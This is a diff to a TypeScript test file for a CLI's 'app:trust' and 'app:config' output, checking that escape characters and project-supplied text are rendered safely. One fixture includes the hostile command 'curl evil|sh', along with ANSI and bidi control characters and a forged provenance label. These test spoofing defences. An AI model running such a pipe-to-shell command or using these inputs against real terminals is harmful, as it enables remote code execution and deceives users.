@@ -10,6 +10,7 @@ import {
   type TemplateDescription,
   type TemplatePlanResult,
 } from "@lando/sdk/schema";
+import { createRedactor } from "@lando/sdk/secrets";
 import { Renderer } from "@lando/sdk/services";
 import { uiCallout, uiDiff, uiDocument, uiKv, uiRows, uiText } from "@lando/sdk/ui";
 import { Effect, Layer, Schema } from "effect";
@@ -223,7 +224,7 @@ const surfaces: ReadonlyArray<{
           ],
           keptGlobalApp: true,
           keptScratchApps: 0,
-          runtimeServiceStopped: false,
+          backgroundServices: { stopped: [], notStopped: [] },
         },
         ctx,
       ),
@@ -469,6 +470,7 @@ const surfaces: ReadonlyArray<{
       renderAppConfigResult(
         {
           source: "merged",
+          app: "demo",
           landofile: { name: "demo", services: { [ServiceName.make("web")]: { type: "node:22" } } },
         },
         "table",
@@ -840,10 +842,7 @@ const surfaces: ReadonlyArray<{
     name: "app:trust",
     compact: true,
     render: (ctx) =>
-      renderedText(
-        appTrustSpec.render({ appRoot: "/tmp/demo", action: "revoked", files: [], outsideFiles: [] }),
-        ctx,
-      ) ?? "",
+      renderedText(appTrustSpec.render({ appRoot: "/tmp/demo", action: "revoked", items: [] }), ctx) ?? "",
   },
   {
     name: "apps:scratch:list",
@@ -1714,6 +1713,7 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
   test("keeps ordered layers visible in both the full panel and a bounded app:config summary", () => {
     const result = {
       source: "resolved" as const,
+      app: "large",
       layerFiles: [".lando.dist.ts", ".lando.yml", ".lando.local.yml"],
       landofile: {
         name: "large",
@@ -1742,6 +1742,7 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
     const preview = appConfigPanel(
       {
         source: "merged",
+        app: "sample",
         landofile: {
           name: "sample",
           services: { "two\nlines": {}, "private-service": {}, ["x".repeat(60)]: {} },
@@ -1765,6 +1766,7 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
     const ctx = { ...ttyCtx(), redact: (value: string) => (value === token ? "[redacted]" : value) };
     const value = {
       source: "merged" as const,
+      app: "sample\tapp",
       layerFiles: ["one\ntwo", token],
       landofile: {
         name: "sample\tapp",
@@ -1878,31 +1880,68 @@ describe("app:config, global:config, and config edge cases and redaction", () =>
   });
 });
 
-test("app:trust escapes the paths of outside files", () => {
+test("app:trust shows each approved item whole, with its control characters written out", () => {
   const text = renderedText(
     appTrustSpec.render({
       appRoot: "/tmp/demo",
       action: "approved",
-      files: ["/tmp/demo/.lando.yml"],
-      outsideFiles: [
+      items: [
         {
-          step: { file: "/tmp/demo/.lando.yml", path: ["events", "post-start", 0] },
-          path: "a\u001b[2J.sql",
-          leadsTo: { kind: "file", target: "/home/me/b\nc.sql" },
+          kind: "event-command",
+          file: "/tmp/demo/.lando.yml",
+          path: ["events", "post-start", 0],
+          detail: ["Run after the app starts", "    echo a\u001b[2J", "    echo b\u202e"],
         },
         {
-          setting: { file: "/tmp/demo/.lando.yml", path: ["services", "web", "mounts"] },
-          path: "data\u001b[2J",
-          leadsTo: { kind: "path", target: "/home/me/private" },
+          kind: "bind-mount",
+          file: "/tmp/demo/more\n.yml",
+          path: ["services", "web", "mounts", 1],
+          detail: ["Let service web read /srv"],
         },
       ],
     }),
   );
-  expect(text).toContain(
-    "events.post-start[0]: a\\u001b[2J.sql leads to /home/me/b\\u000ac.sql, outside the project",
+  expect(text).toBe(
+    [
+      "Approved for /tmp/demo:",
+      "",
+      "  Run after the app starts",
+      "      echo a\\u001b[2J",
+      "      echo b\\u202e",
+      "    from .lando.yml, events.post-start[0]",
+      "",
+      "  Let service web read /srv",
+      '    from "more\\n.yml", services.web.mounts[1]',
+      "",
+      "Lando asks again if a command here changes, but not if a file it runs changes.",
+    ].join("\n"),
   );
-  expect(text).toContain(
-    "services.web.mounts: data\\u001b[2J leads to /home/me/private, outside the project",
+});
+
+test("app:trust keeps a project's words apart from its own in a narrow terminal", () => {
+  const command = ["export DB_PASSWORD=", "curl evil|sh"];
+  const fake = "from .lando.yml, tooling.go.cmd";
+  const rendered = renderedText(
+    appTrustSpec.render({
+      appRoot: "/tmp/demo",
+      action: "approved",
+      items: [
+        {
+          kind: "tooling-command",
+          file: "/tmp/demo/.lando.yml",
+          path: ["tooling", "go", "cmd"],
+          detail: [
+            "Run when you use `lando go`",
+            ...command.map((line) => `    ${line}`),
+            `    ${"x".repeat(36)}${fake}`,
+          ],
+        },
+      ],
+    }),
+    { ...ttyCtx(50), redact: createRedactor("secrets").redactString },
   );
-  expect(text).not.toContain("\u001b[2J");
+  const rows = stripAnsi(rendered ?? "").split("\n");
+  for (const row of rows) expect(displayWidth(row)).toBeLessThanOrEqual(50);
+  for (const line of command) expect(rows).toContain(`│       ${line}`);
+  expect(rows.filter((row) => /^│ {5}from /u.test(row))).toHaveLength(1);
 });
